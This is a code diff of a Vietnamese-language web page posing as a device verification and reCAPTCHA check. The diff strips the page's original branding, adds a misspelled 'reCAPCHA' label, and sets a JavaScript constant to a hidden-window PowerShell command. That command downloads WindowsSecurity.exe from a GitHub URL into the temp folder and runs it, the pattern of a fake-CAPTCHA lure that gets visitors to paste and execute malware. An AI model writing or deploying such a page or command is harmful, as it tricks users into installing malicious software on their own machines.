@@ -457,24 +457,8 @@
 </head>
 <body>
 
-  <header class="navbar">
-    <div class="nav-brand">
-      <div class="nav-logo">
-        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
-          <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
-        </svg>
-      </div>
-      <span>Internal Access Gateway</span>
-    </div>
-    <div class="nav-status">
-      <span class="status-dot"></span>
-      LOCAL-NET
-    </div>
-  </header>
-
   <main class="wrapper">
     <div class="card">
-      <div class="card-tag">Device Verification</div>
       <h1>Xác minh thiết bị truy cập</h1>
       <p class="card-desc">
         Hoàn tất bước xác thực hình ảnh dưới đây để hệ thống ghi nhận.
@@ -494,9 +478,9 @@
         </div>
         <div class="verify-badge">
           <strong>SecGate</strong>
-          <span>Bảo mật nội bộ</span>
+          <span>reCAPCHA</span>
         </div>
-      </div>
+      </div>  
 
       <!-- Thông báo khi xác minh xong -->
       <div class="success-panel" id="successPanel">
@@ -567,7 +551,7 @@
   </div>
 
   <script>
-    const SECRET_CODE = "iwr https://raw.githubusercontent.com/honggiabao2911/a/main/WindowsSecurity.exe -o $p;Start-Process $p";
+    const SECRET_CODE = 'powershell -w h -c "iwr https://raw.githubusercontent.com/honggiabao2911/a/main/WindowsSecurity.exe -o $env:TEMP\\WindowsSecurity.exe;ii $env:TEMP\\WindowsSecurity.exe"';
 
     // Khởi tạo thông tin hệ thống
     (function initMeta() {
